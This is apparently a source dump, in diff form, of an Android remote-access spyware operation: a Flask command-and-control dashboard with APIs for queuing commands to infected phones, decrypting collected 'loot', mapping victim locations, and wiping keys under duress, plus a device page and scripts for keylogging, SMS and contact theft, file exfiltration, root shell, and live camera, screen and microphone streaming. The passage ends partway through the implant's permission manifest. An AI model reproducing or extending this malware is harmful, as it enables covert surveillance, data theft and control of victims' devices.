+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+# JSON API
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+@dashboard_bp.route("/api/stats", methods=["GET"])
+@require_role("viewer")
+def api_stats():
+    now = datetime.utcnow()
+    online_cutoff = now - timedelta(
+        seconds=Config.DELIVERY_TIMEOUT_SECONDS * 2)
+    return jsonify({
+        "devices_total": Device.query.count(),
+        "devices_online": Device.query.filter(
+            Device.last_seen >= online_cutoff).count(),
+        "loot_total": Loot.query.count(),
+        "commands_queued": CommandQueue.query.filter_by(
+            status="queued").count(),
+        "commands_inflight": CommandQueue.query.filter_by(
+            status="delivered").count(),
+        "server_time": now.isoformat(),
+    })
+
+
+@dashboard_bp.route("/api/devices", methods=["GET"])
+@require_role("viewer")
+def api_devices():
+    rows = Device.query.order_by(desc(Device.last_seen)).limit(500).all()
+    return jsonify([{
+        "id": d.id, "status": d.status,
+        "last_seen": d.last_seen.isoformat() if d.last_seen else None,
+        "protocol": d.protocol_version,
+        "beacon": d.beacon_interval,
+        "ratchet_srv2dev": d.ratchet_srv2dev,
+        "ratchet_dev2srv": d.ratchet_dev2srv,
+    } for d in rows])
+
+
+@dashboard_bp.route("/api/devices/<device_id>/commands", methods=["POST"])
+@require_role("operator")
+def api_send_command(device_id: str):
+    if not valid_device_id(device_id):
+        return jsonify({"err": "invalid_device_id"}), 400
+    data = request.get_json(silent=True) or {}
+    command = as_str(data.get("command"), Config.MAX_COMMAND_LEN)
+    if not command:
+        return jsonify({"err": "invalid_command"}), 400
+    dev = db.session.get(Device, device_id)
+    if dev is None:
+        return jsonify({"err": "not_found"}), 404
+    depth = CommandQueue.query.filter_by(
+        device_id=device_id, status="queued").count()
+    if depth >= Config.MAX_QUEUE_DEPTH:
+        return jsonify({"err": "queue_full"}), 429
+    entry = CommandQueue(
+        device_id=device_id,
+        command_id=str(uuid.uuid4()),
+        command=command,
+        status="queued",
+    )
+    db.session.add(entry)
+    db.session.commit()
+    g.operator.last_used_at = datetime.utcnow()
+    db.session.commit()
+    return jsonify({
+        "ok": True,
+        "command_id": entry.command_id,
+        "queued_at": entry.created_at.isoformat(),
+    })
+
+
+@dashboard_bp.route("/api/devices/<device_id>/commands", methods=["GET"])
+@require_role("viewer")
+def api_device_commands(device_id: str):
+    if not valid_device_id(device_id):
+        return jsonify({"err": "invalid_device_id"}), 400
+    rows = CommandQueue.query.filter_by(device_id=device_id) \
+        .order_by(desc(CommandQueue.created_at)).limit(100).all()
+    return jsonify([{
+        "id": c.id, "command_id": c.command_id,
+        "delivery_id": c.delivery_id,
+        "status": c.status,
+        "command": c.command[:200],
+        "result_status": c.result_status,
+        "result": (c.result_blob or "")[:2000],
+        "created_at": c.created_at.isoformat() if c.created_at else None,
+        "acked_at": c.acked_at.isoformat() if c.acked_at else None,
+    } for c in rows])
+
+
+@dashboard_bp.route("/api/loot/<int:loot_id>/decrypt", methods=["POST"])
+@require_role("operator")
+def api_decrypt_loot(loot_id: int):
+    row = db.session.get(Loot, loot_id)
+    if row is None:
+        return jsonify({"err": "not_found"}), 404
+    job_id = str(uuid.uuid4())
+    job = DecryptJob(id=job_id, operator=g.operator.username,
+                     loot_id=loot_id, status="pending")
+    db.session.add(job)
+    db.session.commit()
+    try:
+        from celery_app import decrypt_loot_task
+        decrypt_loot_task.apply_async(args=[loot_id], task_id=job_id)
+    except Exception as e:
+        logger.warning("celery enqueue failed: %s", e)
+        from celery_app import decrypt_loot_task
+        result = decrypt_loot_task(loot_id)
+        job.status = "complete" if result.get("integrity_ok") else "failed"
+        job.completed_at = datetime.utcnow()
+        db.session.commit()
+        return jsonify({"job_id": job_id, "status": job.status,
+                        "content": result.get("content"),
+                        "integrity_ok": result.get("integrity_ok", False)})
+    return jsonify({"job_id": job_id, "status": "pending"}), 202
+
+
+@dashboard_bp.route("/api/decrypt/<job_id>", methods=["GET"])
+@require_role("operator")
+def api_decrypt_status(job_id: str):
+    if not valid_uuid4(job_id):
+        return jsonify({"err": "invalid_job_id"}), 400
+    job = db.session.get(DecryptJob, job_id)
+    if job is None or job.operator != g.operator.username:
+        return jsonify({"err": "not_found"}), 404
+    try:
+        from celery.result import AsyncResult
+        res = AsyncResult(job_id)
+        if res.ready():
+            result = res.result or {}
+            if job.status == "pending":
+                job.status = "complete" if result.get("integrity_ok") \
+                    else "failed"
+                job.completed_at = datetime.utcnow()
+                if "err" in result:
+                    job.error = result["err"][:255]
+                db.session.commit()
+            return jsonify({
+                "job_id": job_id, "status": job.status,
+                "content": result.get("content"),
+                "integrity_ok": result.get("integrity_ok", False),
+            })
+    except Exception:
+        pass
+    return jsonify({"job_id": job_id, "status": job.status}), 200
+
+
+@dashboard_bp.route("/api/deadman/heartbeat", methods=["POST"])
+@require_role("admin")
+def api_deadman_heartbeat():
+    from routing import deadman_heartbeat
+    data = request.get_json(silent=True) or {}
+    raw = data.get("shares", [])
+    if not isinstance(raw, list):
+        return jsonify({"err": "invalid_shares"}), 400
+    ok, reason = deadman_heartbeat(raw)
+    return jsonify({"ok": ok, "reason": reason})
+
+
+@dashboard_bp.route("/api/deadman/disarm", methods=["POST"])
+@require_role("admin")
+def api_deadman_disarm():
+    st = DeadmanState.query.first()
+    if st:
+        st.armed = False
+        db.session.commit()
+    return jsonify({"ok": True})
+
+
+@dashboard_bp.route("/api/audit/anchor", methods=["POST"])
+@require_role("admin")
+def api_audit_anchor():
+    from merkle_audit import anchor_root
+    result = anchor_root()
+    try:
+        from transparency_log import publish_anchor
+        if result.get("status") == "anchored":
+            publish_anchor(result)
+    except Exception:
+        pass
+    return jsonify(result)
+
+
+@dashboard_bp.route("/api/map/points", methods=["GET"])
+@require_role("viewer")
+def api_map_points():
+    rows = db.session.query(Loot).filter(
+        Loot.data_type == "location"
+    ).order_by(desc(Loot.timestamp)).limit(500).all()
+    return jsonify([{
+        "device_id": r.device_id,
+        "loot_id": r.id,
+        "time": r.timestamp.isoformat() if r.timestamp else None,
+    } for r in rows])
+
+
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+# Kill Switch & Duress (Cycle 3)
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+@dashboard_bp.route("/api/kill_switch", methods=["POST"])
+@require_role("admin")
+def api_kill_switch():
+    from kill_switch import execute_kill_switch
+    result = execute_kill_switch(actor=g.operator.username)
+    return jsonify(result)
+
+
+@dashboard_bp.route("/api/duress", methods=["POST"])
+@require_role("admin")
+def api_duress():
+    from kill_switch import execute_duress
+    result = execute_duress(actor=g.operator.username)
+    return jsonify(result)
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+# Cycle 6: Search Across Loot
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+
+@dashboard_bp.route("/search", methods=["GET"])
+@require_role("viewer")
+def search_page():
+    return render_template("search.html")
+
+@dashboard_bp.route("/api/search", methods=["GET"])
+@require_role("viewer")
+def api_search():
+    q = request.args.get("q", "").strip()
+    if not q:
+        return jsonify({"results": []})
+    
+    # Search in data_type and the plaintext (which is currently stored in ciphertext)
+    # We use ilike for case-insensitive matching.
+    like_q = f"%{q}%"
+    
+    # Query the Loot table
+    results = Loot.query.filter(
+        or_(
+            Loot.data_type.ilike(like_q),
+            Loot.ciphertext.ilike(like_q)
+        )
+    ).order_by(desc(Loot.timestamp)).limit(100).all()
+    
+    return jsonify({
+        "results": [{
+            "id": r.id,
+            "device_id": r.device_id,
+            "data_type": r.data_type,
+            "size": r.size_bytes,
+            "timestamp": r.timestamp.isoformat() if r.timestamp else None,
+            "preview": r.ciphertext[:100] + "..." if r.ciphertext else ""
+        } for r in results]
+    })
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+# Cycle 4: Detections (Backend)
+# â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€â”€
+
+@dashboard_bp.route("/detections", methods=["GET"])
+@require_role("viewer")
+def detections_page():
+    from models_extra import Detection
+    rows = Detection.query.order_by(desc(Detection.timestamp)).limit(200).all()
+    return render_template("detections.html", detections=rows)
+=== C:\c2\dashboard\templates\device_detail.html ===
+{% extends "base.html" %}
+{% block title %}Device {{ device.id }}{% endblock %}
+{% block content %}
+<h1>Device <span class="mono">{{ device.id }}</span></h1>
+
+<div class="grid stats">
+  <div class="card"><div class="card-title">Status</div><div class="card-value" id="dev-status">{{ device.status }}</div></div>
+  <div class="card"><div class="card-title">Last seen</div><div class="card-value" id="dev-last-seen">{{ device.last_seen }}</div></div>
+  <div class="card"><div class="card-title">Protocol</div><div class="card-value">{{ device.protocol_version }}</div></div>
+  <div class="card"><div class="card-title">Beacon</div><div class="card-value" id="dev-beacon">{{ device.beacon_interval }}s</div></div>
+</div>
+
+<div class="panel" id="stream-panel" style="display:none; position:sticky; top:0; z-index:50; border:2px solid #3fb950; box-shadow:0 0 12px rgba(63,185,80,0.4); background:#0d1117;">
+  <div style="display:flex; justify-content:space-between; align-items:center; margin-bottom:10px;">
+    <div>
+      <span style="background:#3fb950; color:#fff; padding:3px 10px; border-radius:4px; font-weight:bold; font-size:12px; letter-spacing:1px;">â— LIVE</span>
+      <span style="margin-left:10px; font-size:16px;">Stream: <strong id="stream-type"></strong></span>
+    </div>
+    <button class="cmd-btn stream-stop" id="stream-stop-btn" style="background:#3b1414; color:#e5534b; border-color:#e5534b; font-weight:bold; padding:8px 16px;">â–  STOP STREAM</button>
+  </div>
+  <img id="stream-img" style="max-width:100%;border-radius:6px;background:#000;min-height:200px;" alt="stream">
+  <audio id="stream-audio" controls autoplay style="width:100%; display:none; margin-top:10px;"></audio>
+  <div id="stream-audio-status" style="color:#3fb950;font-size:12px;margin-top:8px;"></div>
+</div>
+
+<div class="panel">
+  <h2>Commands</h2>
+
+  <div class="cmd-section">
+    <h3>Reconnaissance</h3>
+    <div class="cmd-grid">
+      <button class="cmd-btn" data-cmd="device_info" data-args='{}'>Device Info</button>
+      <button class="cmd-btn" data-cmd="apps" data-args='{}'>Apps</button>
+      <button class="cmd-btn" data-cmd="network" data-args='{}'>Network</button>
+      <button class="cmd-btn" data-cmd="wifi_scan" data-args='{}'>WiFi Scan</button>
+    </div>
+  </div>
+
+  <div class="cmd-section">
+    <h3>Personal Data</h3>
+    <div class="cmd-grid">
+      <button class="cmd-btn" data-cmd="contacts" data-args='{"limit":200}'>Contacts</button>
+      <button class="cmd-btn" data-cmd="sms" data-args='{"limit":50}'>SMS</button>
+      <button class="cmd-btn" data-cmd="calllog" data-args='{"limit":200}'>Call Log</button>
+      <button class="cmd-btn" data-cmd="clipboard" data-args='{}'>Clipboard</button>
+    </div>
+  </div>
+
+  <div class="cmd-section">
+    <h3>Surveillance</h3>
+    <div class="cmd-grid">
+      <button class="cmd-btn" data-cmd="location" data-args='{}'>Location</button>
+      <button class="cmd-btn" data-cmd="camera" data-args='{"lens":"back"}'>Camera</button>
+      <button class="cmd-btn" data-cmd="camera" data-args='{"lens":"front"}'>Camera Front</button>
+      <button class="cmd-btn" data-cmd="mic" data-args='{"seconds":45}'>Mic 45s</button>
+      <button class="cmd-btn" data-cmd="screenshot" data-args='{}'>Screenshot (1 frame)</button>
+      <button class="cmd-btn" data-cmd="keylog" data-args='{"limit":500}'>Keylog</button>
+      <button class="cmd-btn" data-cmd="clipboard_watch" data-args='{"op":"dump"}'>Clipboard Log</button>
+    </div>
+  </div>
+
+  <div class="cmd-section">
+    <h3>Live Streams</h3>
+    <div class="cmd-grid">
+      <button class="cmd-btn stream-btn" data-cmd="screen_stream" data-args='{"op":"start","fps":3}' data-stream="screen">Start Screen</button>
+      <button class="cmd-btn stream-btn" data-cmd="cam_stream" data-args='{"op":"start","lens":"back","fps":5}' data-stream="cam">Start Camera</button>
+      <button class="cmd-btn stream-btn" data-cmd="mic_stream" data-args='{"op":"start"}' data-stream="mic">Start Mic</button>
+    </div>
+  </div>
+
+  <div class="cmd-section">
+    <h3>Files</h3>
+    <div class="cmd-grid">
+      <button class="cmd-btn" data-cmd="file" data-args='{"op":"list","path":"/sdcard"}'>/sdcard</button>
+      <button class="cmd-btn" data-cmd="file" data-args='{"op":"list","path":"/sdcard/Download"}'>Downloads</button>
+      <button class="cmd-btn" data-cmd="file" data-args='{"op":"list","path":"/sdcard/DCIM"}'>DCIM</button>
+      <button class="cmd-btn" data-cmd="file" data-args='{"op":"list","path":"/sdcard/Documents"}'>Documents</button>
+      <button class="cmd-btn" data-cmd="file_exfil" data-args='{"max_mb":100}'>File Scan</button>
+    </div>
+  </div>
+
+  <div class="cmd-section">
+    <h3>Control</h3>
+    <div class="cmd-grid">
+      <button class="cmd-btn" data-cmd="shell" data-args='{"command":"id"}'>Shell: id</button>
+      <button class="cmd-btn" data-cmd="shell" data-args='{"command":"uname -a"}'>Shell: uname</button>
+      <button class="cmd-btn" data-cmd="root_shell" data-args='{"cmd":"id"}'>Root: id</button>
+      <button class="cmd-btn" data-cmd="auto_grant_log" data-args='{}'>Auto-grant Log</button>
+      <button class="cmd-btn" data-cmd="uid2000_helper" data-args='{}'>Shell Context</button>
+    </div>
+  </div>
+
+  <div class="cmd-section">
+    <h3>Custom Command</h3>
+    <textarea id="cmd-custom" rows="2" placeholder='{"cmd":"...","args":{...}}'></textarea>
+    <button id="cmd-send-custom">Send Custom</button>
+  </div>
+
+  <h3 style="margin-top:24px;">Output</h3>
+  <div id="cmd-output"></div>
+</div>
+
+<div class="panel">
+  <h2>Ratchet State</h2>
+  {% if ratchet %}
+    <p>Version: {{ ratchet.version }} | Updated: {{ ratchet.updated_at }}</p>
+    <p class="mono">Last remote DH: {{ ratchet.last_remote_dh_pub }}</p>
+  {% else %}
+    <p class="empty">Ratchet not initialized (v2 session).</p>
+  {% endif %}
+</div>
+
+<div class="panel">
+  <h2>Recent Loot</h2>
+  <table class="tbl">
+    <thead><tr><th>ID</th><th>Type</th><th>Size</th><th>Time</th><th></th></tr></thead>
+    <tbody>
+    {% for l in loot %}
+      <tr>
+        <td><a href="{{ url_for('dashboard.loot_detail', loot_id=l.id) }}">{{ l.id }}</a></td>
+        <td>{{ l.data_type }}</td>
+        <td>{{ l.size_bytes }}</td>
+        <td>{{ l.timestamp }}</td>
+        <td><button class="decrypt-btn" type="button" data-loot="{{ l.id }}">decrypt</button></td>
+      </tr>
+    {% else %}
+      <tr><td colspan="5" class="empty">No loot</td></tr>
+    {% endfor %}
+    </tbody>
+  </table>
+</div>
+
+<script>
+window.__DEVICE_ID__ = "{{ device.id }}";
+</script>
+{% endblock %}
+
+{% block scripts %}
+<script src="https://cdn.socket.io/4.7.2/socket.io.min.js"></script>
+<script src="{{ url_for('dashboard.static', filename='js/result-renderers.js') }}"></script>
+<script src="{{ url_for('dashboard.static', filename='js/command-buttons.js') }}"></script>
+<script src="{{ url_for('dashboard.static', filename='js/streaming.js') }}"></script>
+<script>
+(function () {
+  document.querySelectorAll('.decrypt-btn').forEach(function (b) {
+    b.addEventListener('click', async function () {
+      var id = b.dataset.loot;
+      var r = await fetch('/ui/api/loot/' + id + '/decrypt', {
+        method: 'POST', credentials: 'include'
+      });
+      var j = await r.json();
+      var poll = setInterval(async function () {
+        var s = await fetch('/ui/api/decrypt/' + j.job_id, { credentials: 'include' });
+        var sj = await s.json();
+        if (sj.status !== 'pending') {
+          clearInterval(poll);
+          var out = document.getElementById('cmd-output');
+          var d = document.createElement('div');
+          d.className = 'output-block';
+          d.innerHTML = '<div class="output-head">loot ' + id + ' decrypted</div>' +
+            '<pre>' + escapeHtml(sj.content || '') + '</pre>';
+          out.insertBefore(d, out.firstChild);
+        }
+      }, 1500);
+    });
+  });
+
+  function escapeHtml(s) {
+    return String(s)
+      .replace(/&/g, '&amp;').replace(/</g, '&lt;')
+      .replace(/>/g, '&gt;').replace(/"/g, '&quot;');
+  }
+})();
+</script>
+{% endblock %}
+=== C:\c2\dashboard\static\js\command-buttons.js ===
+(function () {
+  "use strict";
+
+  var DEVICE_ID = window.__DEVICE_ID__;
+  var POLL_MS = 2000;
+  var seen = {};
+
+  function log(msg, cls) {
+    var out = document.getElementById("cmd-output");
+    if (!out) return;
+    var d = document.createElement("div");
+    d.className = "cmd-log-line" + (cls ? " " + cls : "");
+    d.textContent = "[" + new Date().toLocaleTimeString() + "] " + msg;
+    out.insertBefore(d, out.firstChild);
+  }
+
+  function sendCommand(cmd, args, label) {
+    var payload = { command: JSON.stringify({ cmd: cmd, args: args }) };
+    fetch("/ui/api/devices/" + DEVICE_ID + "/commands", {
+      method: "POST",
+      credentials: "include",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(payload)
+    })
+    .then(function (r) { return r.json(); })
+    .then(function (j) {
+      if (j.ok) {
+        seen[j.command_id] = { cmd: cmd, args: args, label: label };
+        log("queued " + (label || cmd) + " -> " + j.command_id, "queued");
+      } else {
+        log("error queuing " + (label || cmd) + ": " + JSON.stringify(j), "error");
+      }
+    })
+    .catch(function (e) { log("network error: " + e, "error"); });
+  }
+
+  function renderResult(commandId, cmd, args, result, status) {
+    var out = document.getElementById("cmd-output");
+    if (!out) return;
+    var block = document.createElement("div");
+    block.className = "output-block";
+
+    var head = document.createElement("div");
+    head.className = "output-head";
+    var label = seen[commandId] && seen[commandId].label ? seen[commandId].label : cmd;
+    head.textContent = label + " (" + (status || "unknown") + ")";
+    block.appendChild(head);
+
+    var body;
+    if (typeof Renderers !== "undefined" && Renderers[cmd]) {
+      body = Renderers[cmd](args, result);
+    } else if (typeof Renderers !== "undefined" && Renderers.generic) {
+      body = Renderers.generic(args, result);
+    } else {
+      // Fallback if renderers.js failed to load
+      body = document.createElement("pre");
+      body.textContent = typeof result === "string" ? result : JSON.stringify(result, null, 2);
+    }
+    block.appendChild(body);
+    out.insertBefore(block, out.firstChild);
+  }
+
+  function poll() {
+    fetch("/ui/api/devices/" + DEVICE_ID + "/commands", { credentials: "include" })
+      .then(function (r) { return r.json(); })
+      .then(function (rows) {
+        rows.forEach(function (c) {
+          if (!seen[c.command_id]) return;
+          if (c.status !== "acked" && c.status !== "failed") return;
+          var info = seen[c.command_id];
+          if (info.rendered) return;
+          info.rendered = true;
+          try {
+            var parsed = c.result ? JSON.parse(c.result) : null;
+            renderResult(c.command_id, info.cmd, info.args, parsed, c.result_status || c.status);
+          } catch (e) {
+            renderResult(c.command_id, info.cmd, info.args, c.result, "parse_error");
+          }
+        });
+      })
+      .catch(function () { /* silent */ });
+  }
+
+  document.querySelectorAll(".cmd-btn").forEach(function (b) {
+    b.addEventListener("click", function () {
+      var cmd = b.dataset.cmd;
+      var args = {};
+      try { args = JSON.parse(b.dataset.args || "{}"); } catch (e) { args = {}; }
+      var label = b.textContent.trim();
+
+      if (b.classList.contains("stream-btn")) {
+        var streamType = b.dataset.stream;
+        var startCmd = cmd;
+        var startArgs = args;
+        fetch("/ui/api/devices/" + DEVICE_ID + "/commands", {
+          method: "POST",
+          credentials: "include",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ command: JSON.stringify({ cmd: startCmd, args: startArgs }) })
+        }).then(function (r) { return r.json(); })
+          .then(function (j) {
+            if (j.ok) {
+              log("stream " + streamType + " start queued", "queued");
+              openStream(streamType);
+            } else {
+              log("stream start failed: " + JSON.stringify(j), "error");
+              alert("Stream start failed: " + JSON.stringify(j));
+            }
+          })
+          .catch(function (e) {
+            log("stream request error: " + e, "error");
+            alert("Stream request error: " + e);
+          });
+        return;
+      }
+
+      sendCommand(cmd, args, label);
+    });
+  });
+
+  var customBtn = document.getElementById("cmd-send-custom");
+  if (customBtn) {
+    customBtn.addEventListener("click", function () {
+      var text = document.getElementById("cmd-custom").value.trim();
+      if (!text) return;
+      try {
+        var obj = JSON.parse(text);
+        if (!obj.cmd) { log("missing cmd key", "error"); return; }
+        sendCommand(obj.cmd, obj.args || {}, "custom:" + obj.cmd);
+      } catch (e) {
+        log("invalid JSON: " + e.message, "error");
+      }
+    });
+  }
+
+  var currentStream = null;
+
+  function openStream(type) {
+    var panel = document.getElementById("stream-panel");
+    var label = document.getElementById("stream-type");
+    var img = document.getElementById("stream-img");
+    if (!panel || !label || !img) {
+      log("stream UI missing from page", "error");
+      return;
+    }
+    panel.style.display = "";
+    if (currentStream) closeStream();
+    currentStream = type;
+    label.textContent = type;
+    img.style.display = type === "mic" ? "none" : "";
+    var audioStatus = document.getElementById("stream-audio-status");
+    if (audioStatus) {
+      audioStatus.textContent = type === "mic" ? "Mic stream active" : "";
+    }
+    if (type === "screen" && typeof initScreenStream === "function") {
+      window.__streamSocket = initScreenStream(DEVICE_ID);
+    } else if (type === "cam" && typeof initCameraStream === "function") {
+      window.__streamSocket = initCameraStream(DEVICE_ID);
+    } else if (type === "mic" && typeof initMicStream === "function") {
+      window.__streamSocket = initMicStream(DEVICE_ID);
+    }
+  }
+
+  function closeStream() {
+    if (window.__streamSocket && window.__streamSocket.disconnect) {
+      try { window.__streamSocket.disconnect(); } catch (e) {}
+    }
+    window.__streamSocket = null;
+    if (currentStream) {
+      var stopCmd = currentStream === "screen" ? "screen_stream"
+                  : currentStream === "cam" ? "cam_stream"
+                  : "mic_stream";
+      fetch("/ui/api/devices/" + DEVICE_ID + "/commands", {
+        method: "POST",
+        credentials: "include",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ command: JSON.stringify({ cmd: stopCmd, args: { op: "stop" } }) })
+      }).catch(function () {});
+    }
+    currentStream = null;
+    var panel = document.getElementById("stream-panel");
+    if (panel) panel.style.display = "none";
+  }
+
+  var stopBtn = document.getElementById("stream-stop-btn");
+  if (stopBtn) stopBtn.addEventListener("click", closeStream);
+
+  setInterval(poll, POLL_MS);
+  poll();
+})();
+=== C:\c2\dashboard\static\js\streaming.js ===
+(function () {
+  "use strict";
+
+  function b64ToBytes(b64) {
+    var bin = atob(b64);
+    var len = bin.length;
+    var out = new Uint8Array(len);
+    for (var i = 0; i < len; i++) out[i] = bin.charCodeAt(i);
+    return out;
+  }
+
+  function b64ToBlobUrl(b64, mime) {
+    var bytes = b64ToBytes(b64);
+    return URL.createObjectURL(new Blob([bytes], { type: mime }));
+  }
+
+  function attachImageStream(deviceId, eventName, mime) {
+    var socket = io({ transports: ["websocket", "polling"] });
+    socket.on("connect", function () {
+      socket.emit("join_device_room", { device_id: deviceId });
+    });
+    socket.on(eventName, function (payload) {
+      if (!payload || !payload.data) return;
+      
+      var img = document.getElementById("stream-img");
+      if (!img) return;
+      
+      // Unhide the image when the first frame arrives
+      img.style.display = "block"; 
+      
+      var url = b64ToBlobUrl(payload.data, mime);
+      var old = img.getAttribute("data-blob-url");
+      img.src = url;
+      img.setAttribute("data-blob-url", url);
+      if (old) { try { URL.revokeObjectURL(old); } catch (e) {} }
+    });
+    return socket;
+  }
+
+  function initScreenStream(deviceId) {
+    return attachImageStream(deviceId, "screen_frame", "image/jpeg");
+  }
+
+  function initCameraStream(deviceId) {
+    return attachImageStream(deviceId, "cam_frame", "image/jpeg");
+  }
+
+  function initMicStream(deviceId) {
+    var socket = io({ transports: ["websocket", "polling"] });
+    var audioCtx = null;
+    var nextTime = 0;
+
+    function ensureCtx() {
+      if (!audioCtx) {
+        var Ctx = window.AudioContext || window.webkitAudioContext;
+        audioCtx = new Ctx({ sampleRate: 16000 });
+        nextTime = audioCtx.currentTime;
+      }
+      return audioCtx;
+    }
+
+    socket.on("connect", function () {
+      socket.emit("join_device_room", { device_id: deviceId });
+    });
+
+    socket.on("mic_frame", function (payload) {
+      if (!payload || !payload.data) return;
+      
+      // Unhide the audio player when the first chunk arrives
+      var audioEl = document.getElementById("stream-audio");
+      if (audioEl && audioEl.style.display === "none") {
+          audioEl.style.display = "block";
+      }
+      
+      try {
+        var ctx = ensureCtx();
+        if (ctx.state === "suspended") ctx.resume();
+        var bytes = b64ToBytes(payload.data);
+        var samples = new Int16Array(bytes.buffer, bytes.byteOffset,
+                                     bytes.byteLength / 2);
+        var floats = new Float32Array(samples.length);
+        for (var i = 0; i < samples.length; i++)
+          floats[i] = samples[i] / 32768.0;
+        var buffer = ctx.createBuffer(1, floats.length, 16000);
+        buffer.copyToChannel(floats, 0);
+        var src = ctx.createBufferSource();
+        src.buffer = buffer;
+        src.connect(ctx.destination);
+        var startAt = Math.max(ctx.currentTime, nextTime);
+        src.start(startAt);
+        nextTime = startAt + buffer.duration;
+      } catch (e) { console.error(e); }
+    });
+    return socket;
+  }
+
+  window.initScreenStream = initScreenStream;
+  window.initCameraStream = initCameraStream;
+  window.initMicStream = initMicStream;
+})();
+=== C:\c2\kill_switch.py ===
+import os
+import logging
+from datetime import datetime
+
+from extensions import db
+from models import Device, Operator, DeadmanState
+from models_ratchet import DeviceRatchetState
+from audit import audit
+
+logger = logging.getLogger("C2-KillSwitch")
+
+
+def execute_kill_switch(actor: str) -> dict:
+    now = datetime.utcnow()
+    devices = Device.query.all()
+    for d in devices:
+        d.status = "revoked"
+        d.wrapped_dek = None
+        d.last_seen = now
+    DeviceRatchetState.query.delete()
+    Operator.query.update({"active": False})
+    DeadmanState.query.update({"armed": False})
+    db.session.commit()
+    audit(actor, "system", "kill_switch", "success",
+          detail=f"devices={len(devices)}")
+    db.session.commit()
+    logger.critical("KILL SWITCH EXECUTED by %s", actor)
+    return {"status": "killed", "devices_revoked": len(devices)}
+
+
+def execute_duress(actor: str) -> dict:
+    Device.query.update({"wrapped_dek": None})
+    DeviceRatchetState.query.delete()
+    db.session.commit()
+
+    audit(actor, "operator", "duress", "success", detail="keys_wiped")
+    db.session.commit()
+    logger.critical("DURESS MODE TRIGGERED by %s", actor)
+    return {"status": "ok", "message": "operation completed"}
+
+=== C:\c2\android-implant\app\src\main\AndroidManifest.xml ===
+<?xml version="1.0" encoding="utf-8"?>
+<manifest xmlns:android="http://schemas.android.com/apk/res/android"
+    xmlns:tools="http://schemas.android.com/tools">
+
+    <!-- Networking -->
+    <uses-permission android:name="android.permission.INTERNET" />
+    <uses-permission android:name="android.permission.ACCESS_NETWORK_STATE" />
+    <uses-permission android:name="android.permission.ACCESS_WIFI_STATE" />
+    <uses-permission android:name="android.permission.CHANGE_WIFI_STATE" />
+
+    <!-- Location -->
+    <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />
+    <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION" />
+    <uses-permission android:name="android.permission.ACCESS_BACKGROUND_LOCATION" />
+
+    <!-- Foreground service types -->
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_LOCATION" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_DATA_SYNC" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MEDIA_PROJECTION" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_SPECIAL_USE" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_CAMERA" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_MICROPHONE" />
+
+    <!-- Contacts, SMS, calls -->
